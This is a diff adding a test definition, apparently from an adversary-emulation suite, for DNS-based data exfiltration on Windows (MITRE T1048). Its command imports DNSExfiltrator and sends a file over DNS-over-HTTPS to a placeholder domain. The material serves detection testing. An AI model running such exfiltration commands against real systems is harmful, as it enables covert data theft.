@@ -1,0 +1,43 @@
+technique_id: T1048
+name: Exfiltration Over Alternative Protocol
+platform: windows
+tests:
+- name: DNSExfiltration (doh)
+  description: "DNSExfiltrator enables the transfer (exfiltration) of a file over\
+    \ a DNS request covert channel. This is basically a data leak testing tool allowing\
+    \ to exfiltrate data over a covert channel.\n!!! Test will fail without a domain\
+    \ under your control with A record and NS record !!! \nSee this github page for\
+    \ more details - https://github.com/Arno0x/DNSExfiltrator"
+  command: 'Import-Module "#{ps_module}"
+
+    Invoke-DNSExfiltrator -i "#{ps_module}" -d #{domain} -p #{password} -doh #{doh}
+    -t #{time} #{encoding}
+
+    '
+  cleanup: ''
+  input_arguments:
+    password:
+      description: Password used to encrypt the data to be exfiltrated
+      type: string
+      default: atomic
+    domain:
+      description: The domain name to use for DNS requests
+      type: string
+      default: target.example.com
+    ps_module:
+      description: DNSExfiltrator powershell ps_module
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\dnsexfil.ps1
+    doh:
+      description: Google or CloudFlare DoH (DNS over HTTP) server
+      type: string
+      default: google
+    time:
+      description: The time in milliseconds to wait between each DNS request
+      type: string
+      default: '500'
+    encoding:
+      description: Set to '-b32' to use base32 encoding of data. Might be required
+        by some DNS resolvers.
+      type: string
+      default: null
